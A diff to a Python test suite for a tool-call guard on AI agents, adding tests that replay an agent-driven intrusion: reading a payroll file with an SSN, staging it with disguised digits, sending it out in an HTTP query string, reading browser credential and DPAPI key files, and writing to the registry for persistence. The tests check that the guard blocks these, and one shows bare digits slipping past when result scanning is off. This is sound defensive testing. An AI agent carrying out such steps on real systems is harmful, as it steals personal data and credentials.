@@ -179,7 +179,7 @@ def test_internal_data_written_to_a_public_sink_is_denied(body):
     _read_customer(guard, session)
     decision = _verdict(guard, "post_comment", session, body=body)
     assert decision.verdict == Verdict.DENY, body
-    assert "returns_sensitive" in decision.reasons[0]
+    assert "sensitive data a tool returned" in decision.reasons[0]
 
 
 def test_data_flow_only_applies_to_public_sinks_and_recorded_values():
@@ -268,6 +268,82 @@ def test_lint_flags_state_changing_names_and_one_sided_data_flow():
     assert "deleteUser: name looks state-changing" in text
     assert "settings_get" not in text
     assert "no public_sink tool" in text
+
+
+# ------------------------------------------- MCP host toolset (agent-driven intrusion replay)
+def _host_policy(tmp_path):
+    from pathlib import Path
+
+    work = tmp_path / "workspace"
+    (work / "out").mkdir(parents=True)
+    (work / "finance").mkdir()
+    for name in ("Login Data", "Local State"):
+        (work / name).write_text("x")
+    text = (Path(__file__).parent.parent / "examples" / "mcp-host.policy.yaml").read_text(
+        encoding="utf-8"
+    )
+    text = text.replace("/srv/agent/workspace", work.as_posix())
+    import yaml
+
+    return Policy.from_dict(yaml.safe_load(text)), work
+
+
+def test_mcp_host_example_replays_the_intrusion_sequence(tmp_path):
+    policy, work = _host_policy(tmp_path)
+    asked: list[str] = []
+    guard = ToolGuard(policy, approver=lambda c, d: asked.append(c.name) or True)
+    session = Session()
+    ledger = work / "finance" / "payroll.csv"
+    ledger.write_text("name,ssn,account\nAna Ruiz,123-45-6789,GB82WEST12345698765432\n")
+
+    def run(name, **args):
+        return guard.execute(
+            ToolCall(name=name, arguments=args), lambda **a: _impl(name, a), session
+        )
+
+    def _impl(name, a):
+        return open(a["path"], encoding="utf-8").read() if name == "fs_read" else "ok"
+
+    # Reconnaissance: the finance file is readable; it holds an SSN.
+    assert "123-45-6789" in run("fs_read", path=str(ledger))
+    # Staging it to a CSV to "read it back" is refused, even with the SSN's dashes removed.
+    for content in ("Ana Ruiz 123-45-6789", "ssn=123456789", "id 123 45 6789"):
+        with pytest.raises(ToolDenied):
+            run("fs_write", path=str(work / "out" / "dump.csv"), content=content)
+    # Out over HTTP, in the query string.
+    with pytest.raises(ToolDenied):
+        run("net_http_get", url="https://api.corp.example/c?d=123456789")
+    # Browser credentials and DPAPI keys are out of reach.
+    for target in ("Login Data", "Local State", "../../AppData/Roaming/Microsoft/Protect/S-1"):
+        with pytest.raises(ToolDenied):
+            run("fs_read", path=str(work / target))
+    # Persistence through the registry is disabled outright.
+    with pytest.raises(ToolDenied):
+        run("reg_write")
+    # Every command goes to a human, and shell injection in a write is refused.
+    assert run("shell_execute", command="whoami") == "ok"
+    assert asked == ["shell_execute"]
+    # An ordinary write after all that still works (it goes to the human: the session is tainted).
+    assert run("fs_write", path=str(work / "out" / "notes.txt"), content="summary ready") == "ok"
+    assert asked == ["shell_execute", "fs_write"]
+
+
+def test_mcp_host_example_without_dlp_results_lets_the_staged_copy_through(tmp_path):
+    policy, work = _host_policy(tmp_path)
+    policy.dataflow.dlp_results = False
+    guard = ToolGuard(policy, approver=lambda c, d: True)
+    session = Session()
+    ledger = work / "finance" / "payroll.csv"
+    ledger.write_text("Ana Ruiz,123-45-6789\n")
+    guard.execute(
+        ToolCall(name="fs_read", arguments={"path": str(ledger)}),
+        lambda path: open(path, encoding="utf-8").read(),
+        session,
+    )
+    call = ToolCall(
+        name="fs_write", arguments={"path": str(work / "out" / "x"), "content": "123456789"}
+    )
+    assert guard.authorize(call, session).allowed  # the bare digits pass DLP on arguments
 
 
 # ------------------------------------------------------------------ gateway
